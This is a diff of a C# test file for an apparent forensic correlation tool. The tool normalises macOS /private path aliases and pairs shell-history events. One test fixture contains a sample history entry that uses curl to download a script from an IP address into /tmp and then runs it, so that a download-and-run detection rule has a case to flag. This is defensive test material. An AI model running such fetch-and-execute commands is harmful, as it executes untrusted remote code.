@@ -52,10 +52,10 @@ public sealed class CorrelationP5W2Tests
     [InlineData("/private/var/folders/ab/x", "/var/folders/ab/x")]
     [InlineData("/Private/Etc/hosts", "/etc/hosts")]
     [InlineData("/private/other/x", "/private/other/x")]
-    public void PathKey_folds_the_macos_private_aliases(string raw, string key) => Assert.Equal(key, JoinKeys.PathKey(raw));
+    public void MacAlias_folds_the_macos_private_aliases(string raw, string key) => Assert.Equal(key, JoinKeys.MacAlias(JoinKeys.PathKey(raw)));
 
     [Fact]
-    public void A_private_tmp_download_joins_a_tmp_run() => Assert.Equal(JoinKeys.PathKey("/tmp/x"), JoinKeys.PathKey("/private/tmp/x"));
+    public void A_private_tmp_download_joins_a_tmp_run() => Assert.Equal(JoinKeys.PathKey("/tmp/x"), JoinKeys.MacAlias(JoinKeys.PathKey("/private/tmp/x")));
 
     [Theory]
     [InlineData("file:///home/raj/menu%20a.png", "/home/raj/menu a.png")]
@@ -228,7 +228,7 @@ public sealed class CorrelationP5W2Tests
     [Fact]
     public void Shelldlrun_a_macos_private_tmp_download_joins_a_tmp_run()
     {
-        One(new[] { Hist("curl -o /private/tmp/p.sh http://203.0.113.9/p.sh"), Hist("/tmp/p.sh") }, "COR-SHELLDLRUN-01");
+        One(new[] { Hist("curl -o /private/tmp/p.sh http://203.0.113.9/p.sh"), Hist("/tmp/p.sh"), Mc("App Usage", ("app", "Foo"), ("start_utc", L(0))) }, "COR-SHELLDLRUN-01");
     }
 
     // ---- COR-SSHKEY-01 ----------------------------------------------------------------------------------------
